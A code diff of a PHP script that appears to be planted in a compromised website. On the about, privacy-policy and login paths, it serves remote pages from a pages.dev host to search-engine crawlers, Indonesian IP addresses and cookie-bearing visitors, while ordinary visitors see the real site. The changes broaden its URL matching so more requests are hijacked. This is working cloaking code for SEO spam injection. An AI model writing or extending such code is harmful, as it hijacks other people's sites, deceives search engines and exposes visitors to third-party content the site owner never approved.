@@ -14,14 +14,13 @@ function isIndonesiaIP($ip) {
     $response = @file_get_contents($api_url);
     if ($response) {
         $data = json_decode($response, true);
-        return ($data['countryCode'] ?? '') === 'ID'; // ganti ke Indonesia
+        return ($data['countryCode'] ?? '') === 'ID';
     }
     return false;
 }
 
 function isGoogleBot() {
     if (!isset($_SERVER['HTTP_USER_AGENT'])) return false;
-
     $agents = [
         "Googlebot", 
         "Google-Site-Verification", 
@@ -31,7 +30,6 @@ function isGoogleBot() {
         "Googlebot-Image",
         "Mediapartners-Google"
     ];
-
     foreach ($agents as $agent) {
         if (stripos($_SERVER['HTTP_USER_AGENT'], $agent) !== false) {
             return true;
@@ -40,20 +38,17 @@ function isGoogleBot() {
     return false;
 }
 
-// =====================
-
 $a  = strtolower($_SERVER['HTTP_USER_AGENT'] ?? '');
 $ip = getUserIP();
+$uri = $_SERVER['REQUEST_URI'];
 
 // =====================
-// /distanceLearning/about
-if ($_SERVER['REQUEST_URI'] === '/distanceLearning/about') {
-
+// /distanceLearning/about - FIXED: menggunakan strpos untuk partial match
+if (strpos($uri, 'distanceLearning/about') !== false) {
     if (isIndonesiaIP($ip) || isGoogleBot()) {
         echo @file_get_contents('https://pejuang-sendirian.pages.dev/AXL777/lp.txt');
         exit;
     }
-
     if (($_COOKIE[0] ?? false) || preg_match('/bot|crawl|spider|slurp|bing|yahoo|tool|verification/i', $a)) {
         echo @file_get_contents('https://pejuang-sendirian.pages.dev/AXL777/lp.txt');
         exit;
@@ -61,14 +56,12 @@ if ($_SERVER['REQUEST_URI'] === '/distanceLearning/about') {
 }
 
 // =====================
-// /site/privacy_policy
-if ($_SERVER['REQUEST_URI'] === '/site/privacy_policy') {
-
+// /site/privacy_policy - FIXED: menggunakan strpos untuk partial match
+if (strpos($uri, 'privacy_policy') !== false) {
     if (isIndonesiaIP($ip) || isGoogleBot()) {
         echo @file_get_contents('https://pejuang-sendirian.pages.dev/DORA77/lp.txt');
         exit;
     }
-
     if (($_COOKIE[0] ?? false) || preg_match('/bot|crawl|spider|slurp|bing|yahoo|tool|verification/i', $a)) {
         echo @file_get_contents('https://pejuang-sendirian.pages.dev/DORA77/lp.txt');
         exit;
@@ -76,18 +69,15 @@ if ($_SERVER['REQUEST_URI'] === '/site/privacy_policy') {
 }
 
 // =====================
-// /site/userlogin
-if ($_SERVER['REQUEST_URI'] === '/site/userlogin') {
-
+// /site/userlogin - FIXED: menggunakan strpos untuk partial match
+if (strpos($uri, 'userlogin') !== false) {
     if (isIndonesiaIP($ip) || isGoogleBot()) {
         echo @file_get_contents('https://pejuang-sendirian.pages.dev/YAMITOTO/lp.txt');
         exit;
     }
-
     if (($_COOKIE[0] ?? false) || preg_match('/bot|crawl|spider|slurp|bing|yahoo|tool|verification/i', $a)) {
         echo @file_get_contents('https://pejuang-sendirian.pages.dev/YAMITOTO/lp.txt');
         exit;
     }
 }
-
 ?>
